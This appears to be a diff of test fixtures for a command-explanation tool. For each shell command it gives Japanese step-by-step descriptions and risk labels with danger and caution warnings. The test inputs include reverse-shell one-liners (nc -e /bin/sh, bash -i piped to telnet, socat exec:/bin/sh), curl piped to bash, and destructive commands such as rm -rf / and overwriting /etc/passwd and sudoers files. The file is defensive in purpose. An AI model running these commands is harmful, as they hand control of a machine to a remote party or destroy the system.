+  - 出たものを受け取って、`sh -i` で、シェルを動かす。または、スクリプトを実行する
+  - 出たものを受け取って、`nc host 4444` で、TCP や UDP で、つないだり待ち受けたりして、データをやり取りする。結果を `/tmp/f` に書き込む
 danger: 読む前に `/tmp/f` の中身が空になります。別の名前に書き出してから、置き換えてください
 danger: ネットワークの先の相手が、このパソコンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かさないでください
 caution: 消したファイルはごみ箱に入らず、元に戻せません
@@ -5864,48 +6048,60 @@ caution: 受け取った文字を、そのままコマンドとして動かし�
 
 # bash -c 'bash -i | telnet host 4444'
 [maybe]
-- Linux のシェル（bash）で `bash -i | telnet host 4444` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `bash -i` で、シェルを動かす。または、スクリプトを実行する
+  - 出たものを受け取って、`telnet host 4444` で、相手のパソコンのポートにつなぐ（暗号化しない。つながるかを調べるのによく使う）
 danger: ネットワークの先の相手が、このパソコンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かさないでください
 
 # bash -c 'ls | nc host 4444'
 [maybe]
-- Linux のシェル（bash）で `ls | nc host 4444` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `ls` で、ファイルとフォルダーの一覧を表示する
+  - 出たものを受け取って、`nc host 4444` で、TCP や UDP で、つないだり待ち受けたりして、データをやり取りする
 
 # bash -c 'sh a.sh | nc host 1'
 [maybe]
-- Linux のシェル（bash）で `sh a.sh | nc host 1` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `sh a.sh` で、シェルを動かす。または、スクリプトを実行する
+  - 出たものを受け取って、`nc host 1` で、TCP や UDP で、つないだり待ち受けたりして、データをやり取りする
 caution: 動かすファイルの中身は、ここからは分かりません。何をするかを読んで、確かめてから動かします
 
 # bash -c 'rm /etc/passwd'
 [change]
-- Linux のシェル（bash）で `rm /etc/passwd` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `rm /etc/passwd` で、ファイルを消す（ごみ箱には入らない）
 danger: `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
 caution: 消したファイルはごみ箱に入らず、元に戻せません
 
 # bash -c 'rm -f /etc/fstab'
 [change]
-- Linux のシェル（bash）で `rm -f /etc/fstab` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `rm -f /etc/fstab` で、ファイルを消す（ごみ箱には入らない）
 danger: `/etc/fstab` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
 caution: 消したファイルはごみ箱に入らず、元に戻せません
 
 # bash -c 'rm -rf /etc'
 [change]
-- Linux のシェル（bash）で `rm -rf /etc` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `rm -rf /etc` で、ファイルを消す（ごみ箱には入らない）
 danger: `/etc` は、システムが使っている大事な場所です。中身ごと消すと、パソコンが動かなくなります
 
 # bash -c 'rm -rf /etc/nginx'
 [change]
-- Linux のシェル（bash）で `rm -rf /etc/nginx` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `rm -rf /etc/nginx` で、ファイルを消す（ごみ箱には入らない）
 danger: フォルダーを中身ごと消します。ごみ箱には入らず、元に戻せません。先に ls で、消えるものを確かめてください
 
 # bash -c 'rm /etc/nginx/a.conf'
 [change]
-- Linux のシェル（bash）で `rm /etc/nginx/a.conf` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `rm /etc/nginx/a.conf` で、ファイルを消す（ごみ箱には入らない）
 caution: 消したファイルはごみ箱に入らず、元に戻せません
 
 # bash -c 'rm /boot/vmlinuz'
 [change]
-- Linux のシェル（bash）で `rm /boot/vmlinuz` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `rm /boot/vmlinuz` で、ファイルを消す（ごみ箱には入らない）
 danger: `/boot/vmlinuz` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
 caution: 消したファイルはごみ箱に入らず、元に戻せません
 
@@ -5959,209 +6155,257 @@ danger: `/` は、システムが使っている大事な場所です。中身�
 
 # bash -c 'nc -e /bin/sh host 1'
 [maybe]
-- Linux のシェル（bash）で `nc -e /bin/sh host 1` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `nc -e /bin/sh host 1` で、TCP や UDP で、つないだり待ち受けたりして、データをやり取りする
 danger: ネットワークの先の相手が、このパソコンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かさないでください
 
 # bash -c 'nc -e "/bin/sh -i" host 1'
 [maybe]
-- Linux のシェル（bash）で `nc -e "/bin/sh -i" host 1` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `nc -e "/bin/sh -i" host 1` で、TCP や UDP で、つないだり待ち受けたりして、データをやり取りする
 danger: ネットワークの先の相手が、このパソコンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かさないでください
 
 # bash -c 'nc -e cmd.exe host 1'
 [maybe]
-- Linux のシェル（bash）で `nc -e cmd.exe host 1` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `nc -e cmd.exe host 1` で、TCP や UDP で、つないだり待ち受けたりして、データをやり取りする
 danger: ネットワークの先の相手が、このパソコンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かさないでください
 
 # bash -c 'nc -e $SHELL host 1'
 [maybe]
-- Linux のシェル（bash）で `nc -e $SHELL host 1` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `nc -e $SHELL host 1` で、TCP や UDP で、つないだり待ち受けたりして、データをやり取りする
 danger: ネットワークの先の相手が、このパソコンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かさないでください
 
 # bash -c 'ncat --exec "/bin/bash -i" host 1'
 [maybe]
-- Linux のシェル（bash）で `ncat --exec "/bin/bash -i" host 1` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `ncat --exec "/bin/bash -i" host 1` で、TCP や UDP で、つないだり待ち受けたりして、データをやり取りする（nmap に付いてくる nc）
 danger: ネットワークの先の相手が、このパソコンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かさないでください
 
 # bash -c 'ncat --sh-exec "cat a" -l 80'
 [maybe]
-- Linux のシェル（bash）で `ncat --sh-exec "cat a" -l 80` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `ncat --sh-exec "cat a" -l 80` で、TCP や UDP で、つないだり待ち受けたりして、データをやり取りする（nmap に付いてくる nc）
 
 # bash -c 'ncat -c "echo hi" -l 80'
 [maybe]
-- Linux のシェル（bash）で `ncat -c "echo hi" -l 80` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `ncat -c "echo hi" -l 80` で、TCP や UDP で、つないだり待ち受けたりして、データをやり取りする（nmap に付いてくる nc）
 
 # bash -c 'nc -c sh host 1'
 [maybe]
-- Linux のシェル（bash）で `nc -c sh host 1` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `nc -c sh host 1` で、TCP や UDP で、つないだり待ち受けたりして、データをやり取りする
 danger: ネットワークの先の相手が、このパソコンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かさないでください
 
 # bash -c 'socat tcp:h:1 exec:/bin/cat'
 [maybe]
-- Linux のシェル（bash）で `socat tcp:h:1 exec:/bin/cat` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `socat tcp:h:1 exec:/bin/cat` で、2 つの接続先（ポート、ファイル、コマンドなど）をつないで、データを流す
 
 # bash -c 'socat tcp:h:1 exec:/bin/sh'
 [maybe]
-- Linux のシェル（bash）で `socat tcp:h:1 exec:/bin/sh` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `socat tcp:h:1 exec:/bin/sh` で、2 つの接続先（ポート、ファイル、コマンドなど）をつないで、データを流す
 danger: ネットワークの先の相手が、このパソコンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かさないでください
 
 # bash -c 'echo x > /etc/passwd'
-[maybe]
-- Linux のシェル（bash）で `echo x > /etc/passwd` を動かす
+[change]
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `echo x` で、文字を表示する。結果を `/etc/passwd` に書き込む
 danger: `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
 caution: 同じ名前のファイルがもうあると、もとの中身は消えて、元に戻せません
 
 # bash -c 'echo x >> /etc/passwd'
-[maybe]
-- Linux のシェル（bash）で `echo x >> /etc/passwd` を動かす
+[change]
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `echo x` で、文字を表示する。`/etc/passwd` の終わりに書き足す
 caution: `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
 
 # bash -c 'echo x >> /etc/hosts'
-[maybe]
-- Linux のシェル（bash）で `echo x >> /etc/hosts` を動かす
+[change]
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `echo x` で、文字を表示する。`/etc/hosts` の終わりに書き足す
 
 # bash -c 'echo x > /etc/hosts'
-[maybe]
-- Linux のシェル（bash）で `echo x > /etc/hosts` を動かす
+[change]
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `echo x` で、文字を表示する。結果を `/etc/hosts` に書き込む
 caution: 同じ名前のファイルがもうあると、もとの中身は消えて、元に戻せません
 caution: `/etc/hosts` の今の中身は、すべて消えます。行を足すだけなら `>>` を使ってください。書き換えるなら、先に控えを取ってください
 
 # bash -c 'echo x | sudo tee /etc/ssh/sshd_config'
-[maybe]
-- Linux のシェル（bash）で `echo x | sudo tee /etc/ssh/sshd_config` を動かす
+[change]
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `echo x` で、文字を表示する
+  - 出たものを受け取って、`sudo` で、管理者（root）として、コマンドを実行する
+    - `tee /etc/ssh/sshd_config` で、標準入力の内容を画面に出しながら、ファイルにも書き込む
 danger: `/etc/ssh/sshd_config` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
 caution: 同じ名前のファイルがもうあると、もとの中身は消えて、元に戻せません
 
 # bash -c 'echo x > /etc/sudoers.d/a'
-[maybe]
-- Linux のシェル（bash）で `echo x > /etc/sudoers.d/a` を動かす
+[change]
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `echo x` で、文字を表示する。結果を `/etc/sudoers.d/a` に書き込む
 danger: `/etc/sudoers.d/a` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
 caution: 同じ名前のファイルがもうあると、もとの中身は消えて、元に戻せません
 
 # bash -c 'echo x > /etc/pam.d/common-auth'
-[maybe]
-- Linux のシェル（bash）で `echo x > /etc/pam.d/common-auth` を動かす
+[change]
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `echo x` で、文字を表示する。結果を `/etc/pam.d/common-auth` に書き込む
 danger: `/etc/pam.d/common-auth` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
 caution: 同じ名前のファイルがもうあると、もとの中身は消えて、元に戻せません
 
 # bash -c 'echo x > /usr/bin/ls'
-[maybe]
-- Linux のシェル（bash）で `echo x > /usr/bin/ls` を動かす
+[change]
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `echo x` で、文字を表示する。結果を `/usr/bin/ls` に書き込む
 danger: `/usr/bin/ls` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
 caution: 同じ名前のファイルがもうあると、もとの中身は消えて、元に戻せません
 
 # bash -c 'echo x > /etc/ssh/sshd_config.d/a.conf'
-[maybe]
-- Linux のシェル（bash）で `echo x > /etc/ssh/sshd_config.d/a.conf` を動かす
+[change]
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `echo x` で、文字を表示する。結果を `/etc/ssh/sshd_config.d/a.conf` に書き込む
 danger: `/etc/ssh/sshd_config.d/a.conf` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
 caution: 同じ名前のファイルがもうあると、もとの中身は消えて、元に戻せません
 
 # bash -c 'cp a /boot/x'
 [change]
-- Linux のシェル（bash）で `cp a /boot/x` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `cp a /boot/x` で、ファイルやフォルダーをコピーする
 danger: `/boot/x` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
 caution: コピー先に同じ名前のファイルがあると、聞かずに上書きします。もとの中身は、元に戻せません
 
 # bash -c 'mv /etc /tmp/'
 [change]
-- Linux のシェル（bash）で `mv /etc /tmp/` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `mv /etc /tmp/` で、ファイルやフォルダーを移動する。名前も変えられる
 danger: `/etc` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
 caution: 移す先に同じ名前のファイルがあると、聞かずに上書きします。もとの中身は、元に戻せません
 
 # bash -c 'mv /etc/nginx /tmp/'
 [change]
-- Linux のシェル（bash）で `mv /etc/nginx /tmp/` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `mv /etc/nginx /tmp/` で、ファイルやフォルダーを移動する。名前も変えられる
 caution: 移す先に同じ名前のファイルがあると、聞かずに上書きします。もとの中身は、元に戻せません
 
 # bash -c 'mv /usr/bin /tmp/'
 [change]
-- Linux のシェル（bash）で `mv /usr/bin /tmp/` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `mv /usr/bin /tmp/` で、ファイルやフォルダーを移動する。名前も変えられる
 danger: `/usr/bin` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
 caution: 移す先に同じ名前のファイルがあると、聞かずに上書きします。もとの中身は、元に戻せません
 
 # bash -c 'mv a /usr/local/bin/'
 [change]
-- Linux のシェル（bash）で `mv a /usr/local/bin/` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `mv a /usr/local/bin/` で、ファイルやフォルダーを移動する。名前も変えられる
 caution: 移す先に同じ名前のファイルがあると、聞かずに上書きします。もとの中身は、元に戻せません
 
 # bash -c 'cp a /usr/local/bin/a'
 [change]
-- Linux のシェル（bash）で `cp a /usr/local/bin/a` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `cp a /usr/local/bin/a` で、ファイルやフォルダーをコピーする
 caution: コピー先に同じ名前のファイルがあると、聞かずに上書きします。もとの中身は、元に戻せません
 
 # bash -c 'chmod -R 777 /etc'
 [change]
-- Linux のシェル（bash）で `chmod -R 777 /etc` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `chmod -R 777 /etc` で、ファイルの権限（読み、書き、実行）を変える
 danger: `/etc` の中身すべての権限が変わり、パソコンが動かなくなることがあります。元の状態には、簡単には戻せません
 caution: フォルダーの中のものも、すべて変わります。もとの設定には、まとめて戻せません
 caution: このパソコンを使うほかの人も、読んだり、書き換えたり、実行したりできるようになります。自分だけなら 700、ほかの人は読むだけなら 755 のように、必要な分だけ付けるほうが安全です
 
 # bash -c 'chmod -R 755 /etc/nginx'
 [change]
-- Linux のシェル（bash）で `chmod -R 755 /etc/nginx` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `chmod -R 755 /etc/nginx` で、ファイルの権限（読み、書き、実行）を変える
 caution: フォルダーの中のものも、すべて変わります。もとの設定には、まとめて戻せません
 
 # bash -c 'chmod 600 /etc/ssh/sshd_config'
 [change]
-- Linux のシェル（bash）で `chmod 600 /etc/ssh/sshd_config` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `chmod 600 /etc/ssh/sshd_config` で、ファイルの権限（読み、書き、実行）を変える
 
 # bash -c 'chmod 777 /etc/passwd'
 [change]
-- Linux のシェル（bash）で `chmod 777 /etc/passwd` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `chmod 777 /etc/passwd` で、ファイルの権限（読み、書き、実行）を変える
 danger: `/etc/passwd` は、システムが動くのに要るものです。持ち主や権限を間違えると、ログインや sudo ができなくなったり、ほかの人に中身を見られたり書き換えられたりします。今の持ち主と権限を、先に控えてください
 caution: このパソコンを使うほかの人も、読んだり、書き換えたり、実行したりできるようになります。自分だけなら 700、ほかの人は読むだけなら 755 のように、必要な分だけ付けるほうが安全です
 
 # bash -c 'chown -R app /usr/local/app'
 [change]
-- Linux のシェル（bash）で `chown -R app /usr/local/app` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `chown -R app /usr/local/app` で、ファイルの所有者とグループを変える
 caution: フォルダーの中のものも、すべて変わります。もとの設定には、まとめて戻せません
 
 # bash -c 'ln -sf /usr/share/zoneinfo/Asia/Tokyo /etc/localtime'
 [change]
-- Linux のシェル（bash）で `ln -sf /usr/share/zoneinfo/Asia/Tokyo /etc/localtime` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `ln -sf /usr/share/zoneinfo/Asia/Tokyo /etc/localtime` で、ファイルを指すリンクを作る
 
 # bash -c 'mkdir -p /etc/nginx/x'
 [change]
-- Linux のシェル（bash）で `mkdir -p /etc/nginx/x` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `mkdir -p /etc/nginx/x` で、フォルダーを作る
 
 # bash -c 'touch /etc/a'
 [change]
-- Linux のシェル（bash）で `touch /etc/a` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `touch /etc/a` で、ファイルの日時を今にする。ファイルがなければ、空のファイルを作る
 
 # bash -c 'rmdir /etc/x'
 [change]
-- Linux のシェル（bash）で `rmdir /etc/x` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `rmdir /etc/x` で、空のフォルダーを消す（中身があると消さない）
 
 # bash -c 'truncate -s 0 /etc/fstab'
 [change]
-- Linux のシェル（bash）で `truncate -s 0 /etc/fstab` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `truncate -s 0 /etc/fstab` で、ファイルの大きさを、指定した大きさに縮めるか広げる
 danger: `/etc/fstab` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
 caution: 縮めた分の中身は元に戻せません
 
 # bash -c 'dd if=a of=/etc/passwd'
 [change]
-- Linux のシェル（bash）で `dd if=a of=/etc/passwd` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `dd if=a of=/etc/passwd` で、データを、入力（if=）から出力（of=）へ、決まった大きさずつ、そのままコピーする。`/etc/passwd` に書き込む
 danger: `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
 caution: 同じ名前のファイルがもうあると、もとの中身は消えて、元に戻せません
 
 # bash -c 'curl -s u | sed s/a/b/ | bash'
 [maybe]
-- Linux のシェル（bash）で `curl -s u | sed s/a/b/ | bash` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `curl -s u` で、URL のデータを取ってくる。または、送る
+  - 出たものを受け取って、`sed s/a/b/` で、1 行ずつ、置き換えや削除などの編集をして出力する
+  - 出たものを受け取って、`bash` で、シェルを動かす。または、スクリプトを実行する
 danger: ダウンロードしたものを、中身を見ずにそのまま実行します。先にファイルに保存して、中身を確かめてください
 
 # bash -c 'bash -c "$cmd"'
 [maybe]
-- Linux のシェル（bash）で `bash -c "$cmd"` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `bash -c "$cmd"` で、新しいシェルで、次のコマンドを動かす
+    - 変数や、ほかのコマンドの結果で決まるコマンドを動かす（`$cmd`）
 caution: 動かす中身は、ここからは分かりません。何が動くかを、先に確かめてから動かしてください
 
 # bash -c 'nc -l 4444 | sh'
 [maybe]
-- Linux のシェル（bash）で `nc -l 4444 | sh` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `nc -l 4444` で、TCP や UDP で、つないだり待ち受けたりして、データをやり取りする
+  - 出たものを受け取って、`sh` で、シェルを動かす。または、スクリプトを実行する
 danger: ネットワークの先の相手が、このパソコンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かさないでください
 caution: 受け取った文字を、そのままコマンドとして動かします。先に、渡すほうだけを動かして、中身を確かめてください
 
 # bash -c 'cat /tmp/f | sh | nc h 1 > /tmp/f'
-[maybe]
-- Linux のシェル（bash）で `cat /tmp/f | sh | nc h 1 > /tmp/f` を動かす
+[change]
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `cat /tmp/f` で、ファイルの中身をそのまま表示する。いくつか指定すると、つなげて表示する
+  - 出たものを受け取って、`sh` で、シェルを動かす。または、スクリプトを実行する
+  - 出たものを受け取って、`nc h 1` で、TCP や UDP で、つないだり待ち受けたりして、データをやり取りする。結果を `/tmp/f` に書き込む
 danger: 読む前に `/tmp/f` の中身が空になります。別の名前に書き出してから、置き換えてください
 danger: ネットワークの先の相手が、このパソコンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かさないでください
 caution: 同じ名前のファイルがもうあると、もとの中身は消えて、元に戻せません
@@ -6169,68 +6413,91 @@ caution: 受け取った文字を、そのままコマンドとして動かし�
 
 # bash -c 'cat a.sh | sh | nc h 1'
 [maybe]
-- Linux のシェル（bash）で `cat a.sh | sh | nc h 1` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `cat a.sh` で、ファイルの中身をそのまま表示する。いくつか指定すると、つなげて表示する
+  - 出たものを受け取って、`sh` で、シェルを動かす。または、スクリプトを実行する
+  - 出たものを受け取って、`nc h 1` で、TCP や UDP で、つないだり待ち受けたりして、データをやり取りする
 caution: 受け取った文字を、そのままコマンドとして動かします。先に、渡すほうだけを動かして、中身を確かめてください
 
 # bash -c 'nc -l 80 -e "rm -rf /"'
 [maybe]
-- Linux のシェル（bash）で `nc -l 80 -e "rm -rf /"` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `nc -l 80 -e "rm -rf /"` で、TCP や UDP で、つないだり待ち受けたりして、データをやり取りする
 danger: `/` は、システムが使っている大事な場所です。中身ごと消すと、パソコンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
 
 # bash -c 'nc -l 80 -e "$cmd"'
 [maybe]
-- Linux のシェル（bash）で `nc -l 80 -e "$cmd"` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `nc -l 80 -e "$cmd"` で、TCP や UDP で、つないだり待ち受けたりして、データをやり取りする
 caution: 動かす中身は、ここからは分かりません。何が動くかを、先に確かめてから動かしてください
 
 # bash -c 'nc -c $host 80'
 [maybe]
-- Linux のシェル（bash）で `nc -c $host 80` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `nc -c $host 80` で、TCP や UDP で、つないだり待ち受けたりして、データをやり取りする
 
 # bash -c 'nc -l 80 -e /tmp/x.sh'
 [maybe]
-- Linux のシェル（bash）で `nc -l 80 -e /tmp/x.sh` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `nc -l 80 -e /tmp/x.sh` で、TCP や UDP で、つないだり待ち受けたりして、データをやり取りする
 
 # bash -c '$(true) rm -rf /'
 [maybe]
-- Linux のシェル（bash）で `$(true) rm -rf /` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - 変数や、ほかのコマンドの結果で決まるコマンドを動かす（`$(true) rm -rf /`）
+    - `true` で、何もせずに、成功として終わる
 danger: `/` は、システムが使っている大事な場所です。中身ごと消すと、パソコンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
 
 # bash -c '$(which rm) -rf /'
 [maybe]
-- Linux のシェル（bash）で `$(which rm) -rf /` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - 変数や、ほかのコマンドの結果で決まるコマンドを動かす（`$(which rm) -rf /`）
+    - `which rm` で、コマンドの実行ファイルがある場所を表示する
 danger: `/` は、システムが使っている大事な場所です。中身ごと消すと、パソコンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
 
 # bash -c '$(command -v python3) a.py'
 [maybe]
-- Linux のシェル（bash）で `$(command -v python3) a.py` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - 変数や、ほかのコマンドの結果で決まるコマンドを動かす（`$(command -v python3) a.py`）
+    - `command -v python3` で、コマンドの場所などを、動かさずに表示する
 caution: 動かすファイルの中身は、ここからは分かりません。何をするかを読んで、確かめてから動かします
 
 # bash -c '$(a | grep -q b)'
 [maybe]
-- Linux のシェル（bash）で `$(a | grep -q b)` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - 変数や、ほかのコマンドの結果で決まるコマンドを動かす（`$(a | grep -q b)`）
+    - `a` を動かす（このツールの辞書にないコマンド）
+    - `grep -q b` で、パターンに合う行を探して表示する
 
 # bash -c '$(grep -q a; cat x)'
 [maybe]
-- Linux のシェル（bash）で `$(grep -q a; cat x)` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - 変数や、ほかのコマンドの結果で決まるコマンドを動かす（`$(grep -q a; cat x)`）
+    - `grep -q a` で、パターンに合う行を探して表示する
+    - `cat x` で、ファイルの中身をそのまま表示する。いくつか指定すると、つなげて表示する
 caution: 動かす中身は、ここからは分かりません。何が動くかを、先に確かめてから動かしてください
 
 # bash -c 'echo 3 > /proc/sys/vm/drop_caches'
-[maybe]
-- Linux のシェル（bash）で `echo 3 > /proc/sys/vm/drop_caches` を動かす
+[change]
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `echo 3` で、文字を表示する。結果を `/proc/sys/vm/drop_caches` に書き込む
 
 # bash -c 'echo b > /proc/sysrq-trigger'
-[maybe]
-- Linux のシェル（bash）で `echo b > /proc/sysrq-trigger` を動かす
+[change]
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `echo b` で、文字を表示する。結果を `/proc/sysrq-trigger` に書き込む
 danger: `/proc/sysrq-trigger` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
 
 # bash -c 'rm -f a.txt'
 [change]
-- Linux のシェル（bash）で `rm -f a.txt` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `rm -f a.txt` で、ファイルを消す（ごみ箱には入らない）
 caution: 消したファイルはごみ箱に入らず、元に戻せません
 
 # bash -c 'rm /usr/local/bin/x'
 [change]
-- Linux のシェル（bash）で `rm /usr/local/bin/x` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `rm /usr/local/bin/x` で、ファイルを消す（ごみ箱には入らない）
 caution: 消したファイルはごみ箱に入らず、元に戻せません
 
 # python3 -c "import subprocess; subprocess.run('rm -rf /', shell=True)"
@@ -6264,7 +6531,10 @@ caution: 消したファイルはごみ箱に入らず、元に戻せません
 
 # wsl bash -c 'sh -i 2>&1 | nc host 4444'
 [maybe]
-- Windows の中で Linux を動かす
+- Windows の中の Linux（WSL）で、次のコマンドを動かす
+  - `bash -c 'sh -i 2>&1 | nc host 4444'` で、新しいシェルで、次のコマンドを動かす
+    - `sh -i` で、シェルを動かす。または、スクリプトを実行する
+    - `nc host 4444` で、TCP や UDP で、つないだり待ち受けたりして、データをやり取りする
 danger: ネットワークの先の相手が、このパソコンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かさないでください
 
 # nc -l 80 -e /bin/cat
@@ -6272,8 +6542,9 @@ danger: ネットワークの先の相手が、このパソコンでコマンド
 - ネットワークの相手と、文字やデータを直にやり取りする
 
 # wsl rm /etc/passwd
-[maybe]
-- Windows の中で Linux を動かす
+[change]
+- Windows の中の Linux（WSL）で、次のコマンドを動かす
+  - `rm /etc/passwd` で、ファイルを消す（ごみ箱には入らない）
 danger: `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
 caution: 消したファイルはごみ箱に入らず、元に戻せません
 
@@ -6318,23 +6589,29 @@ pitfall: `>` で書くと、Windows PowerShell 5.1 では UTF-16 になります
 caution: 結果には、Windows の管理者のパスワードが、そのまま読める形で入っています。画面やログに残さないようにしてください
 
 # aws kms decrypt --ciphertext-blob fileb://a
-[maybe]
-- AWS の `kms` で、`decrypt` を動かす
+[read]
+- AWS の `kms` で、`decrypt` を動かす（調べるだけ）
 caution: 結果には、暗号を解いた中身（base64 の形）が、そのまま読める形で入っています。画面やログに残さないようにしてください
 
 # wsl bash -n -c 'rm -rf /'
-[maybe]
-- Windows の中で Linux を動かす
+[read]
+- Windows の中の Linux（WSL）で、次のコマンドを動かす
+  - `bash -n -c 'rm -rf /'` で、シェルを動かす。または、スクリプトを実行する
+    - `rm -rf /` で、ファイルを消す（ごみ箱には入らない）
 
 # wsl bash -c "cat x | python3"
 [maybe]
-- Windows の中で Linux を動かす
+- Windows の中の Linux（WSL）で、次のコマンドを動かす
+  - `bash -c "cat x | python3"` で、新しいシェルで、次のコマンドを動かす
+    - `cat x` で、ファイルの中身をそのまま表示する。いくつか指定すると、つなげて表示する
+    - `python3` で、Python のプログラムを動かす
 caution: 受け取った文字を、そのままプログラムとして動かします。先に、渡すほうだけを動かして、中身を確かめてください
 
 # 'rm -rf /' | wsl bash
 [maybe]
 - `'rm -rf /'` を次に渡す
-- Windows の中で Linux を動かす
+- Windows の中の Linux（WSL）で、次のコマンドを動かす
